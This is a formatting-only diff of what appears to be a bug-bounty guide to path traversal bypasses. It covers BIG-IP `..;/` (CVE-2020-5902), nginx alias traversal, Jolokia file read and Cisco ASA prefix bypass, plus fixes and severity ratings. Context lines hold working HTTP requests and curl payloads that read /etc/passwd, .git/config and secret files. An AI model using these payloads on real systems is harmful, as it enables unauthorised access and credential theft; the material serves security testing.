@@ -5,6 +5,7 @@
 Traversal techniques exploiting interpretation gaps between stack components — proxies, web servers, app frameworks, OS APIs — each applying different normalization/parsing. Beyond classic `../`: unconventional chars (`..;/`, `!`) or platform constructs (Windows device names, UNC) passing sanitization but resolving to traversals in backend.
 
 Common in:
+
 - Reverse proxy setups where proxy/backend parse semicolons or trailing slashes differently
 - Java management endpoints using non-standard delimiters
 - Network appliances with auth based on path prefix not resolved path
@@ -42,7 +43,7 @@ Host: target.example.com
 ### High-Value Files on BIG-IP
 
 | File | Content |
-|------|---------|
+| ------ | --------- |
 | `/etc/passwd` | User list |
 | `/etc/hosts` | Internal hostnames |
 | `/config/bigip.conf` | Virtual server, pool, iRule config |
@@ -71,16 +72,18 @@ curl --path-as-is 'https://target.example.com/assets/../.git/config'
 ### High-Value Targets
 
 | Path | Content |
-|------|---------|
+| ------ | --------- |
 | `../.git/config` | Repo remotes, branch info |
 | `../build.sbt` / `../pom.xml` / `../package.json` | Build config, dep versions |
 | `../.env` | Env secrets |
 | `../conf/application.conf` | Framework secrets, DB creds |
 
 **Fix:**
+
 ```nginx
 if ($request_uri ~ "\.\./") { return 404; }
 ```
+
 Or use `root` instead of `alias`, ensure trailing-slash consistency.
 
 ---
@@ -150,6 +153,7 @@ Host: target.example.com
 ```
 
 **Detection:**
+
 1. Probe `/jolokia/` — `200 OK` JSON `"status":200` = unauth
 2. `/jolokia/list` for `com.sun.management:type=DiagnosticCommand`
 3. LFI payload — `root:x:0:0` confirms
@@ -161,6 +165,7 @@ Host: target.example.com
 ## Variant 5: Network Appliance Auth Boundary Path Prefix Bypass (Cisco ASA)
 
 Cisco ASA/FTD URL prefixes for auth zones:
+
 - `/+CSCOU+/` — unauth (outside)
 - `/+CSCOE+/` — auth (inside)
 
@@ -188,23 +193,27 @@ curl -sk "https://target.example.com/+CSCOU+/../+CSCOE+/files/file_list.json?pat
 LFI variants (1, 2, 4): confirm with `/etc/passwd` first. Auth-bypass (3, 5): demonstrate access to auth-required resource.
 
 **Variant 1 (BIG-IP):**
+
 ```http
 GET /..;/tmui/locallb/workspace/fileRead.jsp?fileName=/etc/passwd HTTP/1.1
 Host: target.example.com
 ```
 
 **Variant 2 (Nginx alias):**
+
 ```bash
 curl --path-as-is 'https://target.example.com/assets/../.git/config'
 ```
 
 **Variant 4 (Jolokia):**
+
 ```http
 GET /jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd HTTP/1.1
 Host: target.example.com
 ```
 
 **Variant 5 (Cisco ASA):**
+
 ```bash
 curl -sk "https://target.example.com/+CSCOU+/../+CSCOE+/files/file_list.json?path=%2bCSCOE%2b"
 ```
@@ -212,7 +221,7 @@ curl -sk "https://target.example.com/+CSCOU+/../+CSCOE+/files/file_list.json?pat
 ### Impact by Variant
 
 | Variant | Severity | Impact |
-|---------|----------|--------|
+| --------- | ---------- | -------- |
 | BIG-IP `..;/` (CVE-2020-5902) | Critical (P1) | Unauth LFI → cred/config exposure; RCE chain |
 | Nginx `alias` traversal | High (P2) | Source, secrets, `.git` exposure |
 | Node.js UNC device-name (CVE-2025-27210) | Medium (P3) | File read escape on Windows |
